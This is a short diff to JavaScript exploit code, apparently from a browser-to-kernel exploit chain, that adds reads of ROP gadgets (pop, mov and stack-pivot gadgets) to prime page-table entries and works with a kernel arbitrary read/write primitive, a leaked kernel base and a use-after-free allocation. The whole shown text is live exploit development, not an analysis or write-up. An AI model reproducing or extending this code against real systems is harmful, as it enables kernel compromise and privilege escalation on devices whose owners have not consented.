@@ -27,11 +27,19 @@ function init() {
 
   make_karw_pipe();
 
-  // read to init pte so that kernel context can use it
+  // read gadgets to init pte so that kernel context can use it
+  arw.view(impl.wk_LEAVE_RET).getBInt(0, true);
   arw.view(impl.lc_getcontext).getBInt(0, true);
+  arw.view(impl.wk_POP_RAX_RET).getBInt(0, true);
+  arw.view(impl.wk_POP_RBX_RET).getBInt(0, true);
+  arw.view(impl.wk_POP_RSI_RET).getBInt(0, true);
+  arw.view(impl.wk_POP_RDI_RET).getBInt(0, true);
   arw.view(impl.wk_ADD_RAX_RDI_RET).getBInt(0, true);
   arw.view(impl.wk_MOV_RSP_RDI_RET).getBInt(0, true);
+  arw.view(impl.wk_MOV_RAX_QWORD_PTR_RDI_RET).getBInt(0, true);
+  arw.view(impl.wk_MOV_QWORD_PTR_RDI_RAX_RET).getBInt(0, true);
   arw.view(impl.wk_MOV_QWORD_PTR_RDI_RSI_RET).getBInt(0, true);
+  arw.view(impl.wk_PUSH_QWORD_PTR_RBX_JMP_QWORD_PTR_RAX).getBInt(0, true);
 
   logger.info('Environment init completed !!');
 }
@@ -261,7 +269,7 @@ function make_karw() {
   kernel_base = kview(kq).getBInt(0x60, true).sub(impl.k_kl_lock);
   logger.debug(`kernel_base: ${kernel_base}`);
 
-  // addr of UAF malloc 
+  // addr of UAF malloc
   const apm_clone_data = arw.view(context).getBInt(0, true).sub(0x30);
   logger.debug(`apm_clone_data: ${apm_clone_data}`);
 
